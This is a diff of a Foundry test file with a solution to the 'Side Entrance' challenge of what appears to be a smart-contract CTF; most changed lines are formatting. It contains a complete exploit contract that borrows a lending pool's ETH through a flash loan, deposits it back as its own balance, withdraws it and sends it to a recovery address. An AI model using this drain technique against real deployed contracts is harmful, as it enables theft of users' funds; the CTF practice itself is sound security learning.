@@ -5,7 +5,6 @@ pragma solidity =0.8.25;
 import {Test, console} from "forge-std/Test.sol";
 import {SideEntranceLenderPool} from "../../src/side-entrance/SideEntranceLenderPool.sol";
 
-
 contract SideEntranceChallenge is Test {
     address deployer = makeAddr("deployer");
     address player = makeAddr("player");
@@ -46,9 +45,8 @@ contract SideEntranceChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_sideEntrance() public checkSolvedByPlayer {
-        AttackSideEntrance attackContract = new AttackSideEntrance(address(pool), player,recovery);
+        AttackSideEntrance attackContract = new AttackSideEntrance(address(pool), player, recovery);
         attackContract.attack(ETHER_IN_POOL);
-          
     }
 
     /**
@@ -60,35 +58,31 @@ contract SideEntranceChallenge is Test {
     }
 }
 
-contract AttackSideEntrance  {
+contract AttackSideEntrance {
     SideEntranceLenderPool public pool;
     address public player;
     address public recovery;
+
     constructor(address _pool, address _player, address _recovery) {
         pool = SideEntranceLenderPool(_pool);
         player = _player;
         recovery = _recovery;
     }
 
-
-
     function execute() external payable {
         // when flashloan call execute, the pool is already transfered money inside
         uint256 amount = msg.value;
         pool.deposit{value: amount}();
-
     }
 
     function attack(uint256 amount) external {
         //1. call flashloan which call the execute function to deposite
         pool.flashLoan(amount);
         // then withdraw , because protocol noted the balance
-        pool.withdraw();  
-        // finally send the money to recovery    
-        (bool success, ) = recovery.call{value: amount}("");  
+        pool.withdraw();
+        // finally send the money to recovery
+        (bool success,) = recovery.call{value: amount}("");
     }
-      // to receive ETH from withdraw, then send to recovery
-    receive() external payable {    
-    }
-    
+    // to receive ETH from withdraw, then send to recovery
+    receive() external payable {}
 }
